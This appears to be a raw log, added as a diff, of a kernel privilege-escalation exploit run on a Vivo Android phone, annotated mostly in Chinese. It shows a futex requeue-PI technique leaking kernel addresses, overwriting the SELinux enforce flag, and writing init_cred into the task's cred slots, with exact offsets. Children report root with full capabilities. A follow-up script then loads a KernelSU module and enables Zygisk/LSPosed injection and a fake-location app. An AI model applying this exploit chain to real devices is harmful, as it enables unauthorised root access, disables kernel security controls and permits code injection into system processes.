@@ -1,0 +1,311 @@
+=== PROD2 start Tue Dec  1 22:16:08     2026 ===
+booted@3
+load=12
+load=14
+load=16
+load=17
+load=18
+load=19
+load=18
+load=17
+load=16
+load=15
+load=14
+load=13
+load=12
+load=11
+load=10
+load=9
+load=9
+load=10
+load=10
+load=10
+LOAD TIMEOUT go anyway
+../ksu-build/kernelsu_prod.ko: 1 file pushed, 0 skipped. 51.9 MB/s (409176 bytes in 0.008s)
+../ksu-build/fixuts_dev.ko: 1 file pushed, 0 skipped. 17.5 MB/s (77952 bytes in 0.004s)
+post_prod2.sh: 1 file pushed, 0 skipped. 0.9 MB/s (1802 bytes in 0.002s)
+build/kstest: 1 file pushed, 0 skipped. 27.6 MB/s (2139656 bytes in 0.074s)
+chk_final2.sh: 1 file pushed, 0 skipped. 0.4 MB/s (773 bytes in 0.002s)
+chk_module_inject.sh: 1 file pushed, 0 skipped. 0.2 MB/s (597 bytes in 0.004s)
+-rwxr-xr-x 1 shell shell 2144616 2026-12-01 04:20 /data/local/tmp/absmod
+-rw-rw-rw- 1 shell shell  409176 2026-12-01 22:02 /data/local/tmp/kernelsu_prod.ko
+build/perfips: 1 file pushed, 0 skipped. 59.0 MB/s (2145320 bytes in 0.035s)
+loops=90112000
+/data/local/tmp/ips.txt: 1 file pulled, 0 skipped. 38.1 MB/s (4820945 bytes in 0.121s)
+SLIDE_RESULT: SLIDE 24f4400000
+S=24f4400000
+build/prbin: 1 file pushed, 0 skipped. 20.4 MB/s (84432 bytes in 0.004s)
+[I] futex words C=0x7f28006000 PI=0x7f28007000 N=0x7f28008000
+[I] ops FW=11 FCMP=12 LOCKPI=6 UNLOCKPI=7 PRIVATE=128
+[*] slide=24f4400000 target=ffffffe506d2d358 fake_lock=ffffffe506d2d370
+[+] 之前 sysname hex(前40字节) = 4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303[M] main 的 comm = [gm38cf]  USEMAIN=1
+[EH] 读 /data/local/tmp/ghost_sen_state 失败 errno=2(No such file or directory)
+[SEN] 上轮状态文件 /data/local/tmp/ghost_sen_state ⇒ senfail=0 (0=干净起步)
+[-] 钉到 CPU6 失败 ⇒ 退而钉到 CPU5
+[M1] 观察线程启动 base=4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000[W] 我的 comm = [gh38cf38d1] (相2 靠它在 /proc/sla 里认出自己)
+[W] lock C ret=0 errno=22
+[W] 进 WAIT_REQUEUE_PI 前实测 prio=120
+[O] lock PI ret=0 errno=0
+[-] 钉到 CPU6 失败 ⇒ 退而钉到 CPU5
+[V] 靶子线程起来了: tid=14547 comm=[gk38cf38d3] (它不参与 futex/链走, 只自报 uid)
+[*] 幽灵已成形(EDEADLK); 等 W 的 futex 超时
+[W] WAIT_REQUEUE_PI ret=-1 errno=110
+[SEN] enforce 文件基线原文 = [1]
+[MAC:before] /proc/sla/wlan_stats               stat=FAIL mode=0000 uid=-1 gid=-1 | open=-1 errno=13(Permission denied)
+[MAC:before] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=-1 errno=13(Permission denied)
+[MAC:before] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] 打之前的 MAC 关卡(应当一格都打不开): 开了 0 格
+[C] 基线 cmdline len=192 = 6c6f675f6275665f6c656e3d324d2072637570646174652e7263755f6578706564697465643d31207263755f6e6f6362733d302d37206b7074693d6f666620636f6e736f6c653d6e756c6c2075736273657269616c5f6e756d6265723d396533626562356220636f6e736f6c652d61743d6e756c6c20636f6e736f6c652d6174636d643d6e756c6c20636f6e736f6c652d6d6f64653d7669766f5f6e6f726d616c5f6d6f646520616e64726f6964626f6f742e756172743d7561727432206669
+[GATE:before] open(/proc/kcore,RDONLY) = -1 errno=2(No such file or directory)
+[GATE:before] open(/sys/kernel/tracing/kprobe_events,RDWR) = -1 errno=13(Permission denied)
+[GATE:before] open(/proc/1/environ,RDONLY) = -1 errno=13(Permission denied)
+[H] 开始 hammer: fake_lock=ffffffe506d2d370 prio=119 SHAPE=2 载荷字=17 NPH=7
+[h] #1 相0 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[G] 载荷: 5 份假 waiter, 起点字 9..49(步长 10), prio 字=起点+8, SHAPE=2
+[HIT] 第 1 发之后 sysname 变了(enforce=1):
+4c696e7501000000000000000000000000000000d83b743cc0ffffff000000000000000058d3d206e5ffffffd83b743cc0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a35332043[LEAK] sysname 变了: 4c696e7501000000000000000000000000000000d83b743cc0ffffff000000000000000058d3d206e5ffffffd83b743cc0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000000000[scan] name+20 = ffffffc03c743bd8  <== 候选 S(非镜像)
+[HIT] 泄漏到 S=ffffffc03c743bd8 ⇒ 带=[ffffffc03c743b90,ffffffc03c743d90) 假lock#2=[ffffffc03c743b90,ffffffc03c743bd8)
+[*] S 已知 ⇒ 进相 1(带内假 lock + 幂等指针写)
+[h] #2 相1 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相1(形状2:指针写): 目的=ffffffe506f18000 值=ffffffe506f30020 假lock=ffffffc03c743c38 prio=119 fops=ffffffc03c743cd8
+[SEN] ★ 相1 第 1 发: enforce 原文 [1] → [0] ⇒ **那一字节被写动了**
+[MAC:after] /proc/sla/wlan_stats               stat=ok mode=0644 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] ★★★ 2 道「只有 SELinux 会拦」的关卡放开 ⇒ **MAC 真的失效了** ★★★
+[SLA] 子进程扫完: err=0 命中=1 task=ffffff98cd7f0000 一致=1 K=0000000000000000 Z1=0000000000000000 Z2=0000000000000000 (wait=0)
+[SLA] main task = ffffff982d504600 (hits 2 agree 1) USEMAIN=1
+[SLA] + 几何校验通过: |MTASK-TASK| = 0xa02eba00 (同 slab 邻域)
+[SLA] ★★★ W 的 task_struct = ffffff98cd7f0000 (1 条记录一致) ⇒ cred 槽 +848 / real_cred 槽 +840
+[SLA] (B) 采信 **算法值** init_cred = ffffffe506d3d528 (kallsyms@1293d528 + slide=24f4400000)
+      窗口众数 0000000000000000(票 0) 只作对照; 二者不同 ⇒ 众数那条是假阳性(它落在 .rodata, 见 analysis §10) ⇒ 按算法值打
+[SEN] ★★★ TASK=ffffff982d504600 ⇒ 相3 写 *(task+0x848)=init_cred (判据: W 自己 getuid)
+[h] #3 相3 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相3(形状2:指针写): 目的=ffffff982d504e48 值=ffffffe506d3d528 假lock=ffffffc03c743c38 prio=119 fops=ffffffc03c743cd8
+[W] 我这轮自报 tid=14545 getuid()=2000 geteuid()=2000 (seq=3)
+[SEN] 相3(写 task+0x848 = ffffffe506d3d528): W 自报 uid=-104 euid=0 (seq 2→3) 预言 uid=-104((task+0x840) 的高 32 位) ⇒ ★★★ 定量命中 ⇒ 槽/值/配对写三者全按几何落地(还差补刀相把 uid 清 0)
+[h] #4 相4 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相4(形状1:纯零写): 目的=ffffffe506d3d52c 值=0000000000000000 假lock=ffffffc03c743c38 prio=119 fops=ffffffc03c743cd8
+[W] 我这轮自报 tid=14545 getuid()=2000 geteuid()=2000 (seq=4)
+[SEN] 相4(纯零写 *(ffffffe506d3d528+4)=0 还原 uid+gid): W 自报 uid=0 euid=0 (seq 3→4) ⇒ ★★★ **主观 cred 已是 init_cred ⇒ uid0 + 全 caps**(还差 real_cred 那一栏)
+[SEN] ★★★ 两发拿到主观 root ⇒ 接着打相5(real_cred)+相6(补刀), 让 /proc 的 real 栏也归 0
+[h] #5 相5 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相5(形状2:指针写): 目的=ffffff982d504e40 值=ffffffe506d3d528 假lock=ffffffc03c743c38 prio=119 fops=ffffffc03c743cd8
+[W] 我这轮自报 tid=14545 getuid()=2000 geteuid()=2000 (seq=5)
+[SEN] 相5(写 task+0x840 = ffffffe506d3d528): /proc/14545/status Uid=-104,0,0,0 Gid=0,0,0,0 (rc=0) 预言 real=-104 ⇒ ★★★ 客观槽也接上了同一份 cred(再补一发把 uid 擦回 0)
+[h] #6 相6 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相6(形状1:纯零写): 目的=ffffffe506d3d52c 值=0000000000000000 假lock=ffffffc03c743c38 prio=119 fops=ffffffc03c743cd8
+[W] 我这轮自报 tid=14545 getuid()=2000 geteuid()=2000 (seq=6)
+[SEN] 相6(第二次纯零写 *(ffffffe506d3d528+4)=0): W 自报 uid=0 euid=0 | /proc/14545 Uid=0,0,0,0 Gid=0,0,0,0 (rc=0) ⇒ ★★★ W 整个人 = uid0 + gid0 + init_cred 的全 caps
+[SEN] ★★★ 四发全部按预言落地(主观+客观都归位) ⇒ 相7 举证 + 开一条可用的 root 通道
+[V] 我亲自 clone 了两个举证孩子 + 一个会话 shell(tid=14547, shellpid=14567)
+KID 14567
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: [X] sen 相7(VICTIM+shell): 会话 shell 的孩子 pid=14567 ⇒ 等它(非 tty 时它跑完举证就自己退出)
+OK
+getenforce: Permissive
+caps: CapEff:	0000003fffffffff
+Seccomp:	0
+[POST] sh /data/local/tmp/post_prod2.sh
+[LEAK] sysname 变了: 4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000000000[X] 会话 shell 已结束(等了 26s / 上限 60s) ⇒ 收尾
+[X] sen 相7(VICTIM): 不 punch, 由靶子线程自己 clone 孩子去继承它的 cred
+[W] 我这轮自报 tid=14545 getuid()=2000 geteuid()=2000 (seq=7)
+[O] lock C ret=0 errno=0
+[H] 结束 tries=6 hit=1 wrote=1 TASK=ffffff982d504600 最终 sysname=4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362[SEN] 收尾清理: (无残留 helper 文件)
+[k] 收尾: 共 2 个孩子挂起; TASK=ffffff982d504600 enforce='0' ⇒ 放它们去 exec
+[k] 放 2 个孩子去 exec(被改过 cred 的那个应当报 uid=0)
+[KID>out] KID 14566
+KID 14565
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: [KID>out] ★★★ 内核亲自给了这个孩子 uid=0(root) ⇒ **临时 root 到手**
+[KID>out] PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+packages.xml: OK
+getenforce: OK
+getenforce: Permissive
+caps: [KID>out] Permissive
+caps: CapEff:	0000003fffffffff
+Seccomp:	0
+CapEff:	0000003fffffffff
+Seccomp:	0
+[k] 共捞回 602 字节; 出现 `uid=0(root)` 即为临时 root 成功
+★ 写落地了: 覆盖层在被打的瞬间确实是活的
+[DONE] 全流程结束(没炸)
+PR RC=0
+=== PR TAIL ===
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: [KID>out] ★★★ 内核亲自给了这个孩子 uid=0(root) ⇒ **临时 root 到手**
+[KID>out] PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+packages.xml: OK
+getenforce: OK
+getenforce: Permissive
+caps: [KID>out] Permissive
+caps: CapEff:	0000003fffffffff
+Seccomp:	0
+CapEff:	0000003fffffffff
+Seccomp:	0
+[k] 共捞回 602 字节; 出现 `uid=0(root)` 即为临时 root 成功
+★ 写落地了: 覆盖层在被打的瞬间确实是活的
+[DONE] 全流程结束(没炸)
+=== POST OUT ===
+<14>[   16.621577] selinux: SELinux: Skipping restorecon_recursive(/sys/module/rmnet_shs) for (/data/media/999/), count 0
+<4>[   16.666938] qmi_helpers: disagrees about version of symbol module_layout
+<4>[   16.791722] qmi_helpers: disagrees about version of symbol module_layout
+<6>[   16.854710] core_get_license_status: cmdrsp_license_result.result = 0x15 for module 0x131ff
+<3>[   16.862954] vivo_ktv_module_enable_get() KTV Not Running ,Topology is 0x0.
+<6>[   35.410722] do_mount pid:6467 comm:main mount /data_mirror/data_de/null/0/com.android.providers.media.module at 0/com.android.providers.media.module, flags:20480
+<6>[   35.410875] do_mount pid:6467 comm:main mount /data_mirror/data_ce/null/0/com.android.providers.media.module at //com.android.providers.media.module, flags:20480
+<6>[   35.411742] do_mount pid:6467 comm:main mount /data_mirror/cur_profiles/0/com.android.providers.media.module at 0/com.android.providers.media.module, flags:20480
+<6>[   35.411818] do_mount pid:6467 comm:main mount /data_mirror/ref_profiles/com.android.providers.media.module at //com.android.providers.media.module, flags:20480
+<4>[   40.430172] ^RSC QoS[WARNING]do_futex uaddr2 value wrong uid 10000   HeapTaskDaemon  6490( rs.media.module  6467) vp00 dy00000000 64bit depth 0 bitweight: 0 pid_invalid 0 uaddr: 000000008f19beb3 uaddr2: 000000009008cff2 op: 0 val: 194f val2: 0 val3: deadbeef
+<4>[   41.848105] RSC vmigrate do_svp_balance uid 10000    binder:6467_2  6501( rs.media.module  6467) cur     0      migration/7    68(     migration/7    68) cpuset: 0-7 on_rq2 state0 pcaller: 0x0 cpu src7 dst5 svp_cnt:2
+<3>[  129.763126] sp_make_afe_callback: module_id: 0x100d1005, instance_id: 0, reserved: 0, param_id: 0, param_size: 32.
+<3>[  130.261712] VIVO_TS_INF[common]vts_game_state_proc:564:module->adjustid_cnt:-22
+<4>[  170.752168] fixuts: no symbol version for module_layout
+--- end module lines ---
+uname_after=Linux
+absmod_rc=0
+resolved from kallsyms: 174/174
+calling init_module len=409176 unbound=0
+init_module OK
+--- modules ---
+kernelsu 438272 0 - Live 0xffffffe4cd609000 (O)
+--- zygiskd rescan + start ---
+--- modules_info ---
+zygisk_vector 64 fd=12 dev=fd:2c ino=01668726 sz=1314816
+zygisk_vector 32 fd=13 dev=fd:2c ino=01890583 sz=946176
+--- zn status ---
+zygote_states:0
+inject_state:1
+root_status:✅KernelSU (33751)
+modules64:1,zygisk_vector
+modules32:1,zygisk_vector
+modules_with_issue:0
+--- start Vector daemon ---
+lspd_pid=14651
+ls: /data/adb/lspd/monitor: No such file or directory
+dex2oat_mounts=2
+--- soft reboot ---
+KILLED_SYSTEM_SERVER
+=== POST PROD2 DONE Tue Dec  1 22:19:39 CST 2026 ===
+=== WAIT REBOOT ===
+iter=1 ss= lspd= zn=
+iter=2 ss=15194 lspd=14651 zn=14630
+iter=3 ss=15194 lspd=14651 zn=14630
+iter=4 ss=15194 lspd=14651 zn=14630
+iter=5 ss=15194 lspd=14651 21910 zn=14630
+iter=6 ss=15194 lspd=14651 zn=14630
+iter=7 ss=15194 lspd=14651 zn=14630
+iter=8 ss=15194 lspd=14651 zn=14630
+iter=9 ss=15194 lspd=14651 zn=14630
+iter=10 ss=15194 lspd=14651 zn=14630
+iter=11 ss=15194 lspd=14651 zn=14630
+iter=12 ss=15194 lspd=14651 zn=14630
+iter=13 ss=15194 lspd=14651 zn=14630
+iter=14 ss=15194 lspd=14651 zn=14630
+=== FINAL ===
+whoami=uid=0(root) gid=0(root) groups=0(root) context=u:r:shell:s0
+enforce=Permissive
+uname=Linux
+ss=15194 lspd=14651 zygiskd=
+--- znctl path ---
+lrwxrwxrwx 1 root root 38 2026-12-01 20:06 /data/adb/ksu/bin/znctl -> /data/adb/modules/zygisksu/bin/zygiskd
+lrwxrwxrwx 1 root root 11 2026-12-01 20:06 /data/adb/modules/zygisksu/bin/zygiskd -> ./zygiskd64
+--- znctl status ---
+version_local:1.5.3-880-22a1bf5-release
+abi:arm64-v8a (primary), armeabi-v7a
+uname:5.4.281-qgki-g00caa393cdd5 aarch64
+android_sdk:34
+version:1.5.3-880-22a1bf5-release
+zygote_states:2
+zygote_state_0:1,0,15061,zygote,3,0
+zygote_state_1:1,1,15060,zygote_secondary,3,0
+inject_state:1
+root_status:✅KernelSU (33751)
+denylist_policy:0
+enforce_denylist:0
+memory_type:0
+linker:1
+--- modules ---
+kernelsu 438272 2 - Live 0xffffffe4cd609000 (O)
+--- manager ---
+/data/adb/modules/meta-overlayfs
+/data/adb/modules/zygisk_vector
+/data/adb/modules/zygisksu
+--- lspd cli ---
+Framework Version: 2.1
+Version Code: 3073
+Enabled Modules: 1
+Status Notification: false
+--- maps vector ---
+5
+--- fake location in ss ---
+2
+--- dex2oat mounts ---
+2
+=== MODULE INJECT ===
+--- ss maps yinshibai ---
+2
+6e7fc06000-6e7fc7c000 r--s 01ada000 fd:2c 2647182                        /data/app/~~WYLMz_NmI5rkIJajlZ2XeA==/com.yinshibai.location-CfcssnIMoahecCx6BujCIQ==/ba
+6f8714d000-6f87159000 r--s 01b52000 fd:2c 2647182                        /data/app/~~WYLMz_NmI5rkIJajlZ2XeA==/com.yinshibai.location-CfcssnIMoahecCx6BujCIQ==/ba
+--- fake location pkg ---
+package:/data/app/~~WYLMz_NmI5rkIJajlZ2XeA==/com.yinshibai.location-CfcssnIMoahecCx6BujCIQ==/base.apk
+--- modules db ---
+-rw-rw---- 1 root root 45056 2026-12-01 22:19 /data/adb/lspd/config/modules_config.db
+-rw------- 1 root root     0 2026-12-01 21:17 /data/adb/lspd/config/modules_config.db-journal
+-rw-rw---- 1 root root 32768 2026-12-01 22:20 /data/adb/lspd/config/modules_config.db-shm
+-rw-rw---- 1 root root 20632 2026-12-01 22:20 /data/adb/lspd/config/modules_config.db-wal
+--- latest verbose tail ---
+LOG=/data/adb/lspd/log/verbose_2026-12-01T22:19:27.179104.log
+[ 2026-12-01T22:19:27.158        0: 14651: 14651 I/VectorDaemon    ] Vector daemon started: lateInject=false, proxy=serial
+[ 2026-12-01T22:19:27.158        0: 14651: 14651 I/VectorDaemon    ] Version 2.1 (3073) commit b09a9787-JingMatrix-Vector
+[ 2026-12-01T22:19:27.164        0: 14651: 14651 D/nativeloader    ] InitApexLibraries:
+  com_android_art: libnativehelper.so
+  com_android_i18n: libicui18n.so:libicuuc.so:libicu.so
+  com_android_neuralnetworks: libneuralnetworks.so
+[ 2026-12-01T22:19:27.164        0: 14651: 14651 D/nativeloader    ] InitDefaultPublicLibraries for_preload=0: libandroid.so:libaaudio.so:libamidi.so:libbinder_ndk.so:libc.so:libcamera2ndk.so:libclang
+[ 2026-12-01T22:19:27.164        0: 14651: 14651 D/nativeloader    ] Configuring clns-1 for other apk . target_sdk_version=0, uses_libraries=ALL, library_path=/system/lib64:/system/system_ext/lib64, p
+[ 2026-12-01T22:19:27.164        0: 14651: 14651 D/nativeloader    ] InitExtendedPublicLibraries: libbinauralrenderer_wrapper.qti.so:libhoaeffects.qti.so:libQOC.qti.so:libupdateprof.qti.so:libthermalc
+[ 2026-12-01T22:19:27.164        0: 14651: 14651 D/nativeloader    ] Extending system_exposed_libraries: libbinauralrenderer_wrapper.qti.so:libhoaeffects.qti.so:libQOC.qti.so:libupdateprof.qti.so:libt
+[ 2026-12-01T22:19:27.165        0: 14651: 14651 D/nativeloader    ] InitVendorPublicLibraries: libqti-perfd-client.so:libadsprpc.so:libcdsprpc.so:libsdsprpc.so:libfastcvopt.so:liblistensoundmodel2.so
+[ 2026-12-01T22:19:27.165        0: 14651: 14651 D/nativeloader    ] InitProductPublicLibraries: 
+[ 2026-12-01T22:19:27.176        0: 14651: 14651 I/VectorDex2Oat   ] Detected /apex/com.android.art/bin/dex2oat32 -> Assigned Index 0
+[ 2026-12-01T22:19:27.177        0: 14651: 14651 I/VectorDex2Oat   ] Detected /apex/com.android.art/bin/dex2oat64 -> Assigned Index 2
+[ 2026-12-01T22:19:27.177        0: 14651: 14666 I/VectorLogcat    ] Logcat daemon starting
+[ 2026-12-01T22:19:27.183        0: 14651: 14666 I/VectorLogcat    ] New log file: /data/adb/lspd/log/verbose_2026-12-01T22:19:27.179104.log
+[ 2026-12-01T22:19:27.184        0: 14651: 14666 I/VectorLogcat    ] New log file: /data/adb/lspd/log/modules_2026-12-01T22:19:27.184238.log
+[ 2026-12-01T22:19:27.185        0: 14672: 14672 I/VectorNativeDaemon ] Enable dex2oat wrapper
+[ 2026-12-01T22:19:27.185        0: 14672: 14672 E/VectorNativeDaemon ] Failed to resetprop failed with 2: No such file or directory
+[ 2026-12-01T22:19:27.233        0: 14651: 14651 D/VivoConfigStore ] init begin
+[ 2026-12-01T22:19:27.233        0: 14651: 14669 I/VectorDex2Oat   ] Dex2oat wrapper daemon start
+[ 2026-12-01T22:19:27.234        0: 14651: 14669 E/SELinux         ] avc:  denied  { execute_no_trans } for  scontext=u:r:dex2oat:s0 tcontext=u:object_r:dex2oat_exec:s0 tclass=file permissive=1
+[ 2026-12-01T22:19:27.241        0: 14651: 14671 I/VectorWorkarounds ] SQLiteGlobal.sDefaultSyncMode initialized to NORMAL.
+[ 2026-12-01T22:19:27.241        0: 14651: 14671 I/VectorWorkarounds ] SQLiteCompatibilityWalFlags successfully bypassed.
+[ 2026-12-01T22:19:27.246        0: 14651: 14651 D/VivoConfigStore ] key:vivo.software.globaltheme isCached is true and value is true
+--- logcat vector ---
+12-01 22:21:04.947 15194 15304 D Vector  : 	at com.android.internal.os.ZygoteInit.forkSystemServer(ZygoteInit.java:876)
+12-01 22:21:04.947 15194 15304 D Vector  : 	at com.android.internal.os.ZygoteInit.main(ZygoteInit.java:1072)
+12-01 22:21:04.947 15194 15304 D Vector  : Caused by: java.lang.ClassNotFoundException: xposed.dummy.XResourcesSuperClass
+12-01 22:21:04.947 15194 15304 D Vector  : 	... 7 more
+12-01 22:21:08.918 27083 27083 D appproc : app_process main with argv: "/system/bin/app_process" "-Djava.class.path=/data/adb/modules/zygisk_vector/daemon.apk" "/system/bin" "--nice-name=VectorCli" "o
+12-01 22:21:08.931 27083 27083 I VectorCli: Using CollectorTypeCC GC.
+12-01 22:21:09.036 27083 27083 D VectorCli: Time zone APEX ICU file found: /apex/com.android.tzdata/etc/icu/icu_tzdata.dat
+12-01 22:21:09.036 27083 27083 D VectorCli: I18n APEX ICU file found: /apex/com.android.i18n/etc/icu/icudt72l.dat
+12-01 22:21:09.043 27083 27083 E VectorCli: No implementation found for long android.os.Trace.nativeGetEnabledTags() (tried Java_android_os_Trace_nativeGetEnabledTags and Java_android_os_Trace_nativeG
+12-01 22:21:09.044 27083 27083 E VectorCli: No implementation found for long android.os.Trace.nativeGetEnabledTags() (tried Java_android_os_Trace_nativeGetEnabledTags and Java_android_os_Trace_nativeG
+12-01 22:21:09.082 27083 27083 D AndroidRuntime: Calling main entry org.matrix.vector.daemon.Cli
+12-01 22:21:09.194 27083 27083 I VectorCli: System.exit called, status: 0
+done Tue Dec  1 22:21:09     2026
